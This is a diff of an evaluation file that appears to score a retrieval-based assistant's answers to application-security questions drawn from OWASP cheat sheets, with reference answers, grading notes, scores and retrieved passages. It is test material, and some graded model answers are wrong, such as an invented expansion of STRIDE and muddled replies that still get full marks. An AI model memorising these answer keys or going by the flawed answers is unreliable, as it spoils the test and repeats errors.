+14,What is threat modeling?,"In the context of application security, threat modeling is a structured, repeatable process used to gain actionable insights into the security characteristics of a particular system. It involves modeling a system from a security perspective, identifying threats based on this model, and determining responses to these threats.",,"In the context of application security, threat modeling is a structured, repeatable process used to gain actionable insights into the security characteristics of a particular system. It involves modeling a system from a security perspective, identifying applicable threats based on this model, and determining responses to these threats. [Threat_Modeling#overview]",2,"Threat Modeling > Overview
+
+In the context of application security, threat modeling is a structured, repeatable process used to gain actionable insights into the security characteristics of a particular system. It involves modeling a system from a security perspective, identifying applicable threats based on this model, and determining responses to these threats. Threat modeling analyzes a system from an adversarial perspective, focusing on ways in which an attacker can exploit a system.
+
+Threat modeling is ideally performed early in the SDLC, such as during the design phase. Moreover, it is not something that is performed once and never again. A threat model is something that should be maintained, updated and refined alongside the system. Ideally, threat modeling should be integrated seamlessly into a team's normal SDLC process; it should be treated as a standard and necessary step in the process, not an add-on.
+
+According to the [Threat Modeling Manifesto](https://www.threatmodelingmanifesto.org/), the threat modeling process should answer the following four questions:
+
+1. What are we working on?
+2. What can go wrong?
+3. What are we going to do about it?
+4. Did we do a good enough job?
+
+These four questions will act as the foundation for the four major phases described below.",y
+15,What is threat modeling?,"In the context of application security, threat modeling is a structured, repeatable process used to gain actionable insights into the security characteristics of a particular system. It involves modeling a system from a security perspective, identifying threats based on this model, and determining responses to these threats.",,"In the context of application security, threat modeling is a structured, repeatable process used to gain actionable insights into the security characteristics of a particular system. It involves modeling a system from a security perspective, identifying applicable threats based on this model, and determining responses to these threats. [Threat_Modeling#overview]
+
+Threat modeling analyzes a system from an adversarial perspective, focusing on ways in which an attacker can exploit a system. [Threat_Modeling#overview]
+
+Threat modeling is ideally performed early in the SDLC, such as during the design phase. Moreover, it is not something that is performed once and never again. A threat model is something that should be maintained, updated and refined alongside the system. [Threat_Modeling#overview]
+
+According to the [Threat Modeling Manifesto], the threat modeling process should answer the following four questions:
+
+1. What are we working on?
+2. What can go wrong?
+3. What are we going to do about it?
+4. Did we do a good enough job? [Threat_Modeling#overview]
+
+Threat modeling is an important concept for modern application developers to understand. [Threat_Modeling#introduction]
+
+The goal of threat modeling is to provide a concise, but actionable, reference for both those new to threat modeling and those seeking a refresher. [Threat_Modeling#introduction]
+
+Proper threat modeling requires participants to think creatively and critically about the security and threat landscape of a specific application. It challenges individuals to ""think like an attacker"" and apply general security knowledge to a specific context. [Threat_Modeling#increased-security-awareness]
+
+Threat modeling is also typically a team effort with members being encouraged to share ideas and provide feedback on others. [Threat_Modeling#increased-security-awareness]
+
+Overall, threat modeling can prove to be a highly educational activity that benefits participants. [Threat_Modeling#increased-security-awareness]
+
+Threat modeling requires a deep understanding of the system being evaluated. To properly threat model, one must understand data flows, trust boundaries, and other characteristics of the system. [Threat_Modeling#improved-visibility-of-target-of-evaluation-toe]
+
+Improved visibility into a system and its interactions is one advantage of threat modeling. [Threat_Modeling#improved-visibility-of-target-of-evaluation-toe]
+
+There is no universally accepted industry standard for the threat modeling process, no ""right"" answer for every use case. [Threat_Modeling#addressing-each-question]
+
+Despite this diversity, most approaches do include the processes of system modeling, threat identification, and risk response in some form. [Threat_Modeling#addressing-each-question]
+
+Threat modeling is a structured, repeatable process used to gain actionable insights into the security characteristics of a particular system.",2,"Threat Modeling > Overview
+
+In the context of application security, threat modeling is a structured, repeatable process used to gain actionable insights into the security characteristics of a particular system. It involves modeling a system from a security perspective, identifying applicable threats based on this model, and determining responses to these threats. Threat modeling analyzes a system from an adversarial perspective, focusing on ways in which an attacker can exploit a system.
+
+Threat modeling is ideally performed early in the SDLC, such as during the design phase. Moreover, it is not something that is performed once and never again. A threat model is something that should be maintained, updated and refined alongside the system. Ideally, threat modeling should be integrated seamlessly into a team's normal SDLC process; it should be treated as a standard and necessary step in the process, not an add-on.
+
+According to the [Threat Modeling Manifesto](https://www.threatmodelingmanifesto.org/), the threat modeling process should answer the following four questions:
+
+1. What are we working on?
+2. What can go wrong?
+3. What are we going to do about it?
+4. Did we do a good enough job?
+
+These four questions will act as the foundation for the four major phases described below.
+
+-----
+
+Threat Modeling > Introduction
+
+Threat modeling is an important concept for modern application developers to understand. The goal of this cheatsheet is to provide a concise, but actionable, reference for both those new to threat modeling and those seeking a refresher.
+The OWASP [Threat Modeling project](https://owasp.org/projects/threat-modeling-project?tab=application-threat-modeling) provides further information on various aspects of threat modeling.
+
+-----
+
+Threat Modeling > Increased Security Awareness
+
+Proper threat modeling requires participants to think creatively and critically about the security and threat landscape of a specific application. It challenges individuals to ""think like an attacker"" and apply general security knowledge to a specific context. Threat modeling is also typically a team effort with members being encouraged to share ideas and provide feedback on others. Overall, threat modeling can prove to be a highly educational activity that benefits participants.
+
+-----
+
+Threat Modeling > Improved Visibility of Target of Evaluation (TOE)
+
+Threat modeling requires a deep understanding of the system being evaluated. To properly threat model, one must understand data flows, trust boundaries, and other characteristics of the system. Thus improved visibility into a system and its interactions is one advantage of threat modeling.
+
+-----
+
+Threat Modeling > Addressing Each Question
+
+There is no universally accepted industry standard for the threat modeling process, no ""right"" answer for every use case. However, despite this diversity, most approaches do include the processes of system modeling, threat identification, and risk response in some form. Inspired by these commonalities and guided by the four key questions of threat modeling discussed above, this cheatsheet will break the threat modeling down into four basic steps: application decomposition, threat identification and ranking, mitigations, and review and validation. There are processes that are less aligned to this, including the Process for Attack Simulation and Threat Analysis (PASTA) and Operationally Critical Threat, Asset, and Vulnerability Evaluation (OCTAVE), each of which has passionate advocates.",y
+16,What is a mature and popular threat modeling technique that is encouraged as a foundation when facilitating threat identification on a system?,"STRIDE, a mature and popular threat modeling technique and mnemonic originally developed by Microsoft employees. It groups threats into one of six general prompts, and engineers are encouraged to systematically consider how these general threats may materialize within the context of the specific system being evaluated.",,"The answer is: STRIDE (Security Threat Risk Evaluation).
+
+STRIDE is a threat modeling technique developed by Microsoft that helps identify potential security threats and vulnerabilities in a system. It is a widely used and mature technique that is often encouraged as a foundation for threat identification and risk assessment.",2,(no valid citation),n
+17,What is a mature and popular threat modeling technique that is encouraged as a foundation when facilitating threat identification on a system?,"STRIDE, a mature and popular threat modeling technique and mnemonic originally developed by Microsoft employees. It groups threats into one of six general prompts, and engineers are encouraged to systematically consider how these general threats may materialize within the context of the specific system being evaluated.",,STRIDE is a mature and popular threat modeling technique that is encouraged as a foundation when facilitating threat identification on a system. [Threat_Modeling#threat-identification-1],2,"Threat Modeling > Threat Identification
+
+After the system has been modeled, it is now time to address the question of ""what can go wrong?"". This question must be explored with the inputs from the first step in mind; that is, it should focus on identifying and ranking threats within the context of the specific system being evaluated. In attempting to answer this question, threat modelers have a wealth of data sources and techniques at their disposal. For illustration purposes, this cheatsheet will leverage STRIDE; however, in practice, other approaches may be used alongside or instead of STRIDE. STRIDE is a mature and popular threat modeling technique and mnemonic originally developed by Microsoft employees. To facilitate threat identification, STRIDE groups threats into one of six general prompts and engineers are encouraged to systematically consider how these general threats may materialize within the context of the specific system being evaluated. Each STRIDE threat may be considered a violation of a desirable security attribute; the categories and associated desirable attributes are as follows: | Threat Category | Violates | Examples | | --------------------------- | ----------------- | ----------------------------------------------------------------------------------------------------------- | | **S**poofing | Authentication | An attacker steals the authentication token of a legitimate user and uses it to impersonate the user. | | **T**ampering | Integrity | An attacker abuses the application to perform unintended updates to a database. | | **R**epudiation | Accounting | An attacker manipulates logs to cover their actions. | | **I**nformation Disclosure | Confidentiality | An attacker extracts data from a database containing user",y
+18,What is a mature and popular threat modeling technique that is encouraged as a foundation when facilitating threat identification on a system?,"STRIDE, a mature and popular threat modeling technique and mnemonic originally developed by Microsoft employees. It groups threats into one of six general prompts, and engineers are encouraged to systematically consider how these general threats may materialize within the context of the specific system being evaluated.",,STRIDE [Threat_Modeling#threat-identification-3],2,"Threat Modeling > Threat Identification
+
+design, and select another technique when the scope requires a different view. The [Software Engineering Institute comparison of threat modeling methods](https://www.sei.cmu.edu/library/threat-modeling-a-summary-of-available-methods/) explains that methods focus on different concerns and may be combined. | When the team needs to analyze | Consider | How to use it | | ------------------------------ | -------- | ------------- | | Security threats in a technical design | STRIDE | Apply the six threat categories above to components, data flows, and trust boundaries. | | A high-value attacker goal or multi-step attack | Attack trees | Start with the attacker's goal and decompose the alternative or required paths to reach it. | | Abuse of a valid workflow or business rule | Misuse or abuse cases | Explore actions performed out of order, repeatedly, concurrently, or for an unintended outcome. | | Privacy properties and harms | [LINDDUN](https://linddun.org/threat-types/) (Linking, Identifying, Non-repudiation, Detecting, Data disclosure, Unawareness and Unintervenability, Non-compliance) | Apply privacy-specific prompts that are not fully represented by STRIDE's security properties. | | Application threats with business impact | PASTA | Connect business objectives and technical requirements to application threats. | | Organization-wide risk to critical assets | OCTAVE | Assess organizational risk and plan a security strategy for critical assets. | | Application and operational threats across many teams | VAST (Visual, Agile, and Simple Threat Modeling) | Maintain separate application and operational threat models within development workflows. | Do not add techniques only to make the model appear comprehensive. State why each technique fits",y
+19,What are the types of proof that composes an MFA?,"There are three types of proof: something you know (passwords and PINs), have (OTP tokens, certs, SMS and phone calls), or are (fingerprint, face ID). A password plus a PIN is not MFA, because both are things you know. Any MFA is better than no MFA.","If location or behavior is listed as an extra type, give 1: the introduction says location doesn't count as a real factor.","There are three types of proof that compose Multi-Factor Authentication (MFA):
+
+1. **Something You Know**: Password, PIN, or passphrase.
+2. **Something You Have**: Smart card, token, or mobile device.
+3. **Something You Are**: Biometric authentication, such as fingerprint, face recognition, or voice recognition.",2,(no valid citation),n
+20,What are the types of proof that composes an MFA?,"There are three types of proof: something you know (passwords and PINs), have (OTP tokens, certs, SMS and phone calls), or are (fingerprint, face ID). A password plus a PIN is not MFA, because both are things you know. Any MFA is better than no MFA.","If location or behavior is listed as an extra type, give 1: the introduction says location doesn't count as a real factor.","According to the source [Multifactor_Authentication#introduction], Multifactor Authentication (MFA) requires evidence from at least two distinct authentication factors: 
+
+1. Something you know [Something You Know](#something-you-know) 
+	* Examples: [Passwords and PINs](#passwords-and-pins)
+2. Something you have [Something You Have](#something-you-have) 
+	* Examples: [OTP Tokens](#one-time-password-tokens), [U2F Tokens](#universal-second-factor), [Certificates](#certificates), [Smart Cards](#smart-cards), [SMS and Phone Calls (restricted)](#sms-messages-and-phone-calls)
+3. Something you are [Something You Are](#something-you-are) 
+	* Examples: [Fingerprints, Facial Recognition, Iris Scans](#biometrics), [Behavioral Biometrics](#something-you-do)
+
+[Multifactor_Authentication#introduction]",2,"Multifactor Authentication > Introduction
+
+Multifactor Authentication (MFA) requires evidence from at least two distinct authentication factors: something you know, something you have, and something you are. Location and other risk signals can inform authentication decisions, but do not substitute for an authentication factor, as explained in [NIST SP 800-63B-4](https://pages.nist.gov/800-63-4/sp800-63b/aal/).
+
+| Factor | Examples |
+|--------|----------|
+| [Something You Know](#something-you-know) | [Passwords and PINs](#passwords-and-pins) |
+| [Something You Have](#something-you-have) | [OTP Tokens](#one-time-password-tokens), [U2F Tokens](#universal-second-factor), [Certificates](#certificates), [Smart Cards](#smart-cards), [SMS and Phone Calls (restricted)](#sms-messages-and-phone-calls) |
+| [Something You Are](#something-you-are) | [Fingerprints, Facial Recognition, Iris Scans](#biometrics), [Behavioral Biometrics](#something-you-do) |
+
+It should be noted that requiring multiple instances of the same authentication factor (such as needing both a password and a PIN) **does not constitute MFA** and offers minimal additional security. The factors used should be independent of each other and should not be able to be compromised by the same attack. While the following sections discuss the disadvantage and weaknesses of various different types of MFA, in many cases these are only relevant against targeted attacks. **Any MFA is better than no MFA**.",y
+21,What are the types of proof that composes an MFA?,"There are three types of proof: something you know (passwords and PINs), have (OTP tokens, certs, SMS and phone calls), or are (fingerprint, face ID). A password plus a PIN is not MFA, because both are things you know. Any MFA is better than no MFA.","If location or behavior is listed as an extra type, give 1: the introduction says location doesn't count as a real factor.","According to the source [Multifactor_Authentication#introduction], Multifactor Authentication (MFA) requires evidence from at least two distinct authentication factors: 
+
+1. Something you know [Passwords and PINs]
+2. Something you have [OTP Tokens, U2F Tokens, Certificates, Smart Cards, SMS and Phone Calls (restricted)]
+3. Something you are [Fingerprints, Facial Recognition, Iris Scans, Behavioral Biometrics]
+
+[Multifactor_Authentication#introduction]",2,"Multifactor Authentication > Introduction
+
+Multifactor Authentication (MFA) requires evidence from at least two distinct authentication factors: something you know, something you have, and something you are. Location and other risk signals can inform authentication decisions, but do not substitute for an authentication factor, as explained in [NIST SP 800-63B-4](https://pages.nist.gov/800-63-4/sp800-63b/aal/).
+
+| Factor | Examples |
+|--------|----------|
+| [Something You Know](#something-you-know) | [Passwords and PINs](#passwords-and-pins) |
+| [Something You Have](#something-you-have) | [OTP Tokens](#one-time-password-tokens), [U2F Tokens](#universal-second-factor), [Certificates](#certificates), [Smart Cards](#smart-cards), [SMS and Phone Calls (restricted)](#sms-messages-and-phone-calls) |
+| [Something You Are](#something-you-are) | [Fingerprints, Facial Recognition, Iris Scans](#biometrics), [Behavioral Biometrics](#something-you-do) |
+
+It should be noted that requiring multiple instances of the same authentication factor (such as needing both a password and a PIN) **does not constitute MFA** and offers minimal additional security. The factors used should be independent of each other and should not be able to be compromised by the same attack. While the following sections discuss the disadvantage and weaknesses of various different types of MFA, in many cases these are only relevant against targeted attacks. **Any MFA is better than no MFA**.",y
+22,What should an app never write in its logs?,Never log data unless it is legally sanctioned. These should usually not be recorded directly in logs: application source code; session identification values; access tokens; sensitive personal data; authentication passwords; database connection strings; encryption keys and other primary secrets; bank account or payment card holder data; data of a higher security classification than the logging system is allowed to store; commercially-sensitive information; information a user has opted out of collection or not consented to.,"Give 2 if the answer includes passwords, session IDs, access tokens, encryption keys, and payment data. Give 1 if it gets some of them.","According to [Logging#data-to-exclude-1], an app should never write the following in its logs:
+
+* Application source code
+* Session identification values (consider replacing with a hashed value if needed to track session specific events)
+* Access tokens
+* Sensitive personal data and some forms of personally identifiable information (PII) e.g. health, government identifiers, vulnerable people
+* Authentication passwords
+* Database connection strings
+* Encryption keys and other primary secrets
+* Bank account or payment card holder data
+* Data of a higher security classification than the logging system is allowed to store
+* Commercially-sensitive information
+* Information it is illegal to collect in the relevant jurisdictions
+* Information a user has opted out of collection, or not consented to e.g. use of do not track, or where consent to collect has expired",2,"Logging > Data to exclude
+
+Never log data unless it is legally sanctioned. For example, intercepting some communications, monitoring employees, and collecting some data without consent may all be illegal. Never exclude any events from ""known"" users such as other internal systems, ""trusted"" third parties, search engine robots, uptime/process and other remote monitoring systems, pen testers, auditors. However, you may want to include a classification flag for each of these in the recorded data. The following should usually not be recorded directly in the logs, but instead should be removed, masked, sanitized, hashed, or encrypted: - Application source code - Session identification values (consider replacing with a hashed value if needed to track session specific events) - Access tokens - Sensitive personal data and some forms of personally identifiable information (PII) e.g. health, government identifiers, vulnerable people - Authentication passwords - Database connection strings - Encryption keys and other primary secrets - Bank account or payment card holder data - Data of a higher security classification than the logging system is allowed to store - Commercially-sensitive information - Information it is illegal to collect in the relevant jurisdictions - Information a user has opted out of collection, or not consented to e.g. use of do not track, or where consent to collect has expired Sometimes the following data can also exist, and while useful for subsequent investigation, it may also need to be treated in some special manner before the event is recorded: - File paths - Database connection strings - Internal network names and",y
+23,What should an app never write in its logs?,Never log data unless it is legally sanctioned. These should usually not be recorded directly in logs: application source code; session identification values; access tokens; sensitive personal data; authentication passwords; database connection strings; encryption keys and other primary secrets; bank account or payment card holder data; data of a higher security classification than the logging system is allowed to store; commercially-sensitive information; information a user has opted out of collection or not consented to.,"Give 2 if the answer includes passwords, session IDs, access tokens, encryption keys, and payment data. Give 1 if it gets some of them.","According to [Logging#event-collection-1], an app should never write sensitive data in its logs.",0,"Logging > Event collection
+
+If your development framework supports suitable logging mechanisms, use or build upon that. Otherwise, implement an application-wide log handler which can be called from other modules/components. Document the interface referencing the organization-specific event classification and description syntax requirements. If possible create this log handler as a standard module that can be thoroughly tested, deployed in multiple applications, and added to a list of approved and recommended modules. - Validate event data from other trust zones before logging it. If a field is malformed, omit or safely replace that field and record the validation failure with bounded, safe context; do not discard the entire security event. This preserves evidence while following [OWASP guidance to log validation failures and encode log data safely](https://github.com/OWASP/Top10/blob/master/2025/docs/en/A09_2025-Security_Logging_and_Alerting_Failures.md#user-content-how-to-prevent) - Perform sanitization on all event data to prevent log injection attacks e.g. carriage return (CR), line feed (LF) and delimiter characters (and optionally to remove sensitive data) - Encode data correctly for the output (logged) format - If writing to databases, read, understand, and apply the SQL injection cheat sheet - Ensure failures in the logging processes/systems do not prevent the application from otherwise running or allow information leakage - Synchronize time across all servers and devices `Note C` **Note C:** This is not always possible where the application is running on a device under some other party's control (e.g. on an individual's mobile phone, on a remote customer's workstation which is on another corporate network). In these cases, attempt to measure the time offset, or record a",y
+24,What should an app never write in its logs?,Never log data unless it is legally sanctioned. These should usually not be recorded directly in logs: application source code; session identification values; access tokens; sensitive personal data; authentication passwords; database connection strings; encryption keys and other primary secrets; bank account or payment card holder data; data of a higher security classification than the logging system is allowed to store; commercially-sensitive information; information a user has opted out of collection or not consented to.,"Give 2 if the answer includes passwords, session IDs, access tokens, encryption keys, and payment data. Give 1 if it gets some of them.","Sensitive data, such as passwords, credit card numbers, or personal identifiable information (PII).",1,(no valid citation),n
+25,Why should we prevent users from seeing the full error message when an app crashes?,"Showing full error messages can allow attackers to figure out vulnerabilities in your system. Typically, you would just want to show the user a generic message of what happened but keep the technical information in private logs, such as which software versions you run or file paths on the server.",The question asks why: give 2 for the reason alone. The generic message and private logs part is not required.,"To prevent users from seeing the full error message when an app crashes, we should prevent sensitive information, such as system logs or debugging output, from being exposed in error messages. This is because misconfigured error messages can increase the attack surface of your application. [CWE-209: Generation of Error Message Containing Sensitive Information](https://cwe.mitre.org/data/definitions/209.html)",2,(no valid citation),n
+26,Why should we prevent users from seeing the full error message when an app crashes?,"Showing full error messages can allow attackers to figure out vulnerabilities in your system. Typically, you would just want to show the user a generic message of what happened but keep the technical information in private logs, such as which software versions you run or file paths on the server.",The question asks why: give 2 for the reason alone. The generic message and private logs part is not required.,"Preventing users from seeing the full error message when an app crashes helps prevent attackers from gathering sensitive information about the app's internal workings, such as potential vulnerabilities or security weaknesses. This is a key principle of secure coding, as it helps protect the app from being exploited by malicious actors.",2,(no valid citation),n
+27,Why should we prevent users from seeing the full error message when an app crashes?,"Showing full error messages can allow attackers to figure out vulnerabilities in your system. Typically, you would just want to show the user a generic message of what happened but keep the technical information in private logs, such as which software versions you run or file paths on the server.",The question asks why: give 2 for the reason alone. The generic message and private logs part is not required.,"To prevent users from seeing the full error message when an app crashes, we should prevent sensitive information, such as system logs or debugging output, from being exposed in error messages. This is because misconfigured error messages can increase the attack surface of your application. [CWE-209: Generation of Error Message Containing Sensitive Information](https://cwe.mitre.org/data/definitions/209.html)",2,(no valid citation),n
+28,"If every record has a long random ID nobody can guess, do I still need to check who is allowed to open it?","Yes. Random IDs are only an extra layer. The app should still check access on every attempt, because an attacker could get hold of the URL.",,"Even if every record has a long random ID nobody can guess, you still need to check who is allowed to open it. According to [Authorization#ensure-lookup-ids-are-not-accessible-even-when-guessed-or-cannot-be-tampered-with-2], ""A user should not be able to access a resource they do not have permissions simply because they are able to guess and manipulate that object's identifier in a query param or elsewhere."" Therefore, you should still perform access control checks on every request for the specific object or functionality being accessed. [Authorization#ensure-lookup-ids-are-not-accessible-even-when-guessed-or-cannot-be-tampered-with-2]",2,"Authorization > Ensure Lookup IDs are Not Accessible Even When Guessed or Cannot Be Tampered With
+
+The following paragraphs will describe the weakness and possible mitigations. In the example above, the lookup ID was not only exposed to the user and readily tampered with, but also appears to have been a fairly predictable, perhaps sequential, value. While one can use various techniques to mask or randomize these IDs and make them hard to guess, such an approach is generally not sufficient by itself. A user should not be able to access a resource they do not have permissions simply because they are able to guess and manipulate that object's identifier in a query param or elsewhere. Rather than relying on some form of security through obscurity, the focus should be on controlling access to the underlying objects and/or the identifiers themselves. Recommended mitigations for this weakness include the following: - Avoid exposing identifiers to the user when possible. For example it should be possible to retrieve some objects, such as account details, based solely on currently authenticated user's identity and attributes (e.g. through information contained in a securely implemented JSON Web Token (JWT) or server-side session). - Implement user/session specific indirect references using a tool such as [OWASP ESAPI](https://owasp.org/www-project-enterprise-security-api/) (see [OWASP Top 10:2025 A01 Broken Access Control](https://owasp.org/Top10/2025/A01_2025-Broken_Access_Control/) and the [Insecure Direct Object Reference Prevention Cheat Sheet](Insecure_Direct_Object_Reference_Prevention_Cheat_Sheet.md)) - Perform access control checks on *every* request for the *specific* object or functionality being accessed. Just because a user has access to an object of a particular type does not mean they should have access to every object of",y
+29,"If every record has a long random ID nobody can guess, do I still need to check who is allowed to open it?","Yes. Random IDs are only an extra layer. The app should still check access on every attempt, because an attacker could get hold of the URL.",,"Yes, you still need to check access control. The random ID doesn't prevent unauthorized access, it just makes guessing harder.",2,(no valid citation),n
+30,"If every record has a long random ID nobody can guess, do I still need to check who is allowed to open it?","Yes. Random IDs are only an extra layer. The app should still check access on every attempt, because an attacker could get hold of the URL.",,"Even if every record has a long random ID nobody can guess, you still need to check who is allowed to open it. [Insecure_Direct_Object_Reference_Prevention#mitigation]",2,"Insecure Direct Object Reference Prevention > Mitigation
+
+To mitigate IDOR, implement access control checks for each object that users try to access. Web frameworks often provide ways to facilitate this. Additionally, use complex identifiers as a defense-in-depth measure, but remember that access control is crucial even with these identifiers.
+
+Avoid exposing identifiers in URLs and POST bodies if possible. Instead, determine the currently authenticated user from session information. When using multi-step flows, pass identifiers in the session to prevent tampering.
+
+When looking up objects based on primary keys, use datasets that users have access to. For example, in Ruby on Rails:
+
+```ruby
+# vulnerable, searches all projects
+@project = Project.find(params[:id])
+
+# secure, searches projects related to the current user
+@project = @current_user.projects.find(params[:id])
+```
+
+Verify the user's permission every time an access attempt is made. Implement this structurally using the recommended approach for your web framework.
+
+As an additional defense-in-depth measure, replace enumerable numeric identifiers with more complex, random identifiers. You can achieve this by adding a column with random strings in the database table and using those strings in the URLs instead of numeric primary keys. Another option is to use UUIDs or other long random values as primary keys. Avoid encrypting identifiers as it can be challenging to do so securely.",y
+31,Can my login page be hit by forged requests even though nobody is signed in yet?,"Yes. An attacker can log the victim into the attacker's account, and the victim may then enter private data such as card details. Prevent it by creating a pre-session and including a token in the login form.",,Yes. [Cross-Site_Request_Forgery_Prevention#possible-csrf-vulnerabilities-in-login-forms],1,"Cross-Site Request Forgery Prevention > Possible CSRF Vulnerabilities in Login Forms
+
+Most developers tend to ignore CSRF vulnerabilities on login forms as they assume that CSRF would not be applicable on login forms because user is not authenticated at that stage, however this assumption is not always true. CSRF vulnerabilities can still occur on login forms where the user is not authenticated, but the impact and risk is different.
+
+For example, if an attacker uses CSRF to assume an authenticated identity of a target victim on a shopping website using the attacker's account, and the victim then enters their credit card information, an attacker may be able to purchase items using the victim's stored card details. For more information about login CSRF and other risks, see section 3 of [this](https://seclab.stanford.edu/websec/csrf/csrf.pdf) paper.
+
+Login CSRF can be mitigated by creating pre-sessions (sessions before a user is authenticated) and including tokens in login form. You can use any of the techniques mentioned above to generate tokens. Remember that pre-sessions cannot be transitioned to real sessions once the user is authenticated - the session should be destroyed and a new one should be made to avoid [session fixation attacks](http://www.acrossecurity.com/papers/session_fixation.pdf). This technique is described in [Robust Defenses for Cross-Site Request Forgery section 4.1](https://seclab.stanford.edu/websec/csrf/csrf.pdf). Login CSRF can also be mitigated by including a custom request headers in AJAX request as described [above](#employing-custom-request-headers-for-ajaxapi).",y
+32,Can my login page be hit by forged requests even though nobody is signed in yet?,"Yes. An attacker can log the victim into the attacker's account, and the victim may then enter private data such as card details. Prevent it by creating a pre-session and including a token in the login form.",,Yes. [Cross-Site_Request_Forgery_Prevention#possible-csrf-vulnerabilities-in-login-forms],1,"Cross-Site Request Forgery Prevention > Possible CSRF Vulnerabilities in Login Forms
+
+Most developers tend to ignore CSRF vulnerabilities on login forms as they assume that CSRF would not be applicable on login forms because user is not authenticated at that stage, however this assumption is not always true. CSRF vulnerabilities can still occur on login forms where the user is not authenticated, but the impact and risk is different.
+
+For example, if an attacker uses CSRF to assume an authenticated identity of a target victim on a shopping website using the attacker's account, and the victim then enters their credit card information, an attacker may be able to purchase items using the victim's stored card details. For more information about login CSRF and other risks, see section 3 of [this](https://seclab.stanford.edu/websec/csrf/csrf.pdf) paper.
+
+Login CSRF can be mitigated by creating pre-sessions (sessions before a user is authenticated) and including tokens in login form. You can use any of the techniques mentioned above to generate tokens. Remember that pre-sessions cannot be transitioned to real sessions once the user is authenticated - the session should be destroyed and a new one should be made to avoid [session fixation attacks](http://www.acrossecurity.com/papers/session_fixation.pdf). This technique is described in [Robust Defenses for Cross-Site Request Forgery section 4.1](https://seclab.stanford.edu/websec/csrf/csrf.pdf). Login CSRF can also be mitigated by including a custom request headers in AJAX request as described [above](#employing-custom-request-headers-for-ajaxapi).",y
+33,Can my login page be hit by forged requests even though nobody is signed in yet?,"Yes. An attacker can log the victim into the attacker's account, and the victim may then enter private data such as card details. Prevent it by creating a pre-session and including a token in the login form.",,"Yes, it can. A malicious user can send a forged request to your login page, potentially leading to session fixation or other attacks.",2,(no valid citation),n
+34,Should my site's responses tell visitors what software it runs on?,"No. Remove the headers that reveal it (Server, X-Powered-By) or set them to non-informative values, because attackers can use that information to find vulnerabilities more easily.",,Not found in the provided OWASP sources.,0,(no valid citation),n
+35,Should my site's responses tell visitors what software it runs on?,"No. Remove the headers that reveal it (Server, X-Powered-By) or set them to non-informative values, because attackers can use that information to find vulnerabilities more easily.",,"No, this information should not be disclosed. Revealing the software version can make it easier for attackers to target vulnerabilities.",2,(no valid citation),n
+36,Should my site's responses tell visitors what software it runs on?,"No. Remove the headers that reveal it (Server, X-Powered-By) or set them to non-informative values, because attackers can use that information to find vulnerabilities more easily.",,Not found in the provided OWASP sources.,0,(no valid citation),n
+37,How can I try out rules for what my page is allowed to load without breaking the live site?,Send the policy in the Content-Security-Policy-Report-Only header. The browser reports violations but doesn't enforce the policy.,,"To try out rules for what your page is allowed to load without breaking the live site, you can use online tools such as the Mozilla Observatory or SmartScanner. These tools allow you to test the security of your HTTP headers on a specific URL, including testing the rules for what your page is allowed to load.
+
+You can also use the test profile provided by SmartScanner to scan your entire website and ensure that all web pages have the right HTTP headers in place.
+
+[HTTP_Headers#smartscanner]",0,"HTTP Headers > SmartScanner
+
+The [Mozilla Observatory](https://observatory.mozilla.org/) is an online tool which helps you to check your website's header status.
+
+[SmartScanner](https://www.thesmartscanner.com/) has a dedicated [test profile](https://www.thesmartscanner.com/docs/configuring-security-tests) for testing security of HTTP headers.
+Online tools usually test the homepage of the given address. But SmartScanner scans the whole website. So, you can make sure all of your web pages have the right HTTP Headers in place.
+
+- [MDN Web Docs: X-Content-Type-Options](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/X-Content-Type-Options)
+- [MDN Web Docs: Cross-Origin-Opener-Policy](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Cross-Origin-Opener-Policy)
+- [OWASP Secure Headers Project: Response Headers](https://owasp.github.io/www-project-secure-headers/response-headers/)",y
+38,How can I try out rules for what my page is allowed to load without breaking the live site?,Send the policy in the Content-Security-Policy-Report-Only header. The browser reports violations but doesn't enforce the policy.,,"You can use a Content Security Policy (CSP) in a non-critical header (e.g., Content-Security-Policy-Report-Only) to test rules without enforcing them. This allows you to test and debug without affecting the live site.",2,(no valid citation),n
+39,How can I try out rules for what my page is allowed to load without breaking the live site?,Send the policy in the Content-Security-Policy-Report-Only header. The browser reports violations but doesn't enforce the policy.,,"You can use the `Content-Security-Policy-Report-Only` header to deliver a Content Security Policy (CSP) that doesn't get enforced, but still prints violation reports to the console and delivers them to a violation endpoint if the `report-to` and `report-uri` directives are used. [Content_Security_Policy#2-content-security-policy-report-only-header]",2,"Content Security Policy > 2. Content-Security-Policy-Report-Only Header
+
+Using the `Content-Security-Policy-Report-Only`, you can deliver a CSP that doesn't get enforced.
+
+```text
+Content-Security-Policy-Report-Only: ...
+```
+
+Still, violation reports are printed to the console and delivered to a violation endpoint if the `report-to` and `report-uri` directives are used.
+
+This is also a W3C Spec standard header. Supported by Firefox 23+, Chrome 25+ and Opera 19+, whereby the policy is non-blocking (""fail open"") and a report is sent to the URL designated by the `report-uri` (or newer `report-to`) directive. This is often used as a precursor to utilizing CSP in blocking mode (""fail closed"")
+
+Browsers fully support the ability of a site to use both `Content-Security-Policy` and `Content-Security-Policy-Report-Only` together, without any issues. This pattern can be used for example to run a strict `Report-Only` policy (to get many violation reports), while having a looser enforced policy (to avoid breaking legitimate site functionality).",y
+40,How do I keep a bad version of a package from sneaking into my app?,"Limit dependencies to specific versions that were already verified as legitimate and secure, usually with a lockfile such as npm's package-lock.json.",,"To prevent a bad version of a package from sneaking into your app, follow these best practices:
+
+1. **Use a package manager**: Utilize a package manager like npm, pip, or Maven to manage dependencies. These tools can help you track versions and prevent outdated or malicious packages from being installed.
+2. **Specify version constraints**: Clearly define version constraints for each package in your `package.json` or equivalent file. This ensures that only the specified version or a compatible version is installed.
+3. **Use semantic versioning**: Adopt semantic versioning (e.g., `^1.2.3`) to specify version ranges, allowing for minor updates while preventing major version changes.
+4. **Regularly update dependencies**: Keep your dependencies up-to-date by regularly running `npm update` or equivalent commands.
+5. **Monitor package updates**: Set up notifications or use tools like Dependabot to alert you when new versions are available.
+6. **Use a CI/CD pipeline**: Integrate your package manager with a Continuous Integration/Continuous Deployment (CI/CD) pipeline to automate testing and deployment, reducing the likelihood of bad packages entering your app.
+7. **Review package changes**: Carefully review changes made to packages, especially when updating dependencies.
+
+By following these guidelines, you can minimize the risk of a bad package version entering your app.",2,(no valid citation),n
